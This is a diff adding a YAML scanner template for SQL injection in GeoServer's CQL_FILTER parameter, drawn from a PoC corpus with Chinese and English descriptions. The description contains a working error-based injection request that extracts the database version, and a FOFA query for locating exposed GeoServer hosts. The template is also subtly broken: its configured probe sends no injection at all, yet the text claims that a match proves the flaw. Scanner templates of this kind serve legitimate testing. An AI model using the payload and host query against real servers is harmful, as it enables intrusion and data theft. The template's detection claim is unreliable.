@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-6909'
+Name: 'G5-2Geoserver-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/geoserver/wfs?request=DescribeFeatureType&version=2.0.0&service=WFS&outputFormat=application/json&typeName='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Referer: http://your-ip/geoserver/index.html
+      Cookie: JSESSIONID=1kfz9gw2euktiwv7gc982xdsr
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】G5-2Geoserver-SQL
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EG5-2Geoserver-SQL%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E GeoServer在预览图层的时候，可以对图层进行数据过滤从而渲染出指定位置的图层。由于未对用户输入进行过滤，在使用需要以数据库作为数据存储的功能时，攻击者可以构造畸形的过滤语法，绕过GeoServer的词法解析从而造成[SQL注入](https://so.csdn.net/so/search?q=SQL%E6%B3%A8%E5%85%A5&spm=1001.2101.3001.7020)，获取服务器中的敏感信息，甚至可能获取数据库服务器权限。 
+  %3C/pre%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3EGeoServer < 2.21.4%3C!-- raw HTML omitted --%3E2.22.0 <= GeoServer < 2.22.2%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970964621207.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Eapp="GeoServer" && country="CN"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /geoserver/ows?service=wfs&version=1.0.0&request=GetFeature&typeName=[查询到的图层名称]&CQL_FILTER=strStartsWith([该图层中的属性名称],'x'')+%3d+true+and+1%3d(SELECT+CAST+((SELECT+version())+AS+INTEGER))+--+')+%3d+true HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: z
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-16958）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116958
+  https://so.csdn.net/so/search?q=SQL%E6%B3%A8%E5%85%A5&spm=1001.2101.3001.7020
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970964621207.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: G5-2Geoserver-SQL
+    Description: |
+      【语料描述】G5-2Geoserver-SQL
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EG5-2Geoserver-SQL%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E GeoServer在预览图层的时候，可以对图层进行数据过滤从而渲染出指定位置的图层。由于未对用户输入进行过滤，在使用需要以数据库作为数据存储的功能时，攻击者可以构造畸形的过滤语法，绕过GeoServer的词法解析从而造成[SQL注入](https://so.csdn.net/so/search?q=SQL%E6%B3%A8%E5%85%A5&spm=1001.2101.3001.7020)，获取服务器中的敏感信息，甚至可能获取数据库服务器权限。 
+      %3C/pre%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3EGeoServer < 2.21.4%3C!-- raw HTML omitted --%3E2.22.0 <= GeoServer < 2.22.2%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970964621207.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Eapp="GeoServer" && country="CN"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /geoserver/ows?service=wfs&version=1.0.0&request=GetFeature&typeName=[查询到的图层名称]&CQL_FILTER=strStartsWith([该图层中的属性名称],'x'')+%3d+true+and+1%3d(SELECT+CAST+((SELECT+version())+AS+INTEGER))+--+')+%3d+true HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: z
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-16958）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-16958)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-16958). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
